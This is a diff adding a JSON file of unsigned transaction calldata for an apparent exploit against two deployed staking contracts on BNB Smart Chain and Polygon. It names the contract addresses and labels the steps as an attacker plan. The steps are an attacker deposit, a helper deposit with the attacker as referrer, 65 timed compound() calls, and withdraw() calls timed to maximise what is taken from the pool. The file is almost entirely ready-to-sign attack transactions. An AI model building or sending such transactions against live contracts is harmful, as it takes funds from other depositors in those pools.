@@ -1,0 +1,54 @@
+{
+ "note": "Reference unsigned calldata; no private key/signature. BSC chainId 56, Polygon chainId 137.",
+ "generated_for": "EX-179",
+ "transactions": [
+  {
+   "stage": "bnb-invest",
+   "step": "attacker plan0 deposit 0.01 BNB",
+   "chainId": 56,
+   "to": "0xB91Ffc5a421D636D24654f3A68c12F62103CD364",
+   "value": "10000000000000000",
+   "data": "0x581c5ae600000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000"
+  },
+  {
+   "stage": "bnb-invest-helper",
+   "step": "helper plan1 deposit 0.01 BNB with attacker as referrer (replace referrer)",
+   "chainId": 56,
+   "to": "0xB91Ffc5a421D636D24654f3A68c12F62103CD364",
+   "value": "10000000000000000",
+   "data": "0x581c5ae600000000000000000000000000000000000000000000000000000000000000010000000000000000000000000000000000000000000000000000000000000001"
+  },
+  {
+   "stage": "bnb-compound",
+   "step": "compound() (repeat 65 times every <=3 days; 3-day spacing optimal for tx count)",
+   "chainId": 56,
+   "to": "0xB91Ffc5a421D636D24654f3A68c12F62103CD364",
+   "value": "0",
+   "data": "0xf69e2046"
+  },
+  {
+   "stage": "bnb-withdraw",
+   "step": "withdraw() after final ~2.81-day wait (preflight checks div+bonus+devFee <= pool)",
+   "chainId": 56,
+   "to": "0xB91Ffc5a421D636D24654f3A68c12F62103CD364",
+   "value": "0",
+   "data": "0x3ccfd60b"
+  },
+  {
+   "stage": "poly-invest",
+   "step": "Polygon stake plan0 deposit 10 POL",
+   "chainId": 137,
+   "to": "0x3DE0FcaC293C4b51D56a4930DD5a1982f9F59181",
+   "value": "10000000000000000000",
+   "data": "0x581c5ae600000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000"
+  },
+  {
+   "stage": "poly-withdraw",
+   "step": "withdraw() after >= ~6.05h (7h maximizes cap to pool)",
+   "chainId": 137,
+   "to": "0x3DE0FcaC293C4b51D56a4930DD5a1982f9F59181",
+   "value": "0",
+   "data": "0x3ccfd60b"
+  }
+ ]
+}
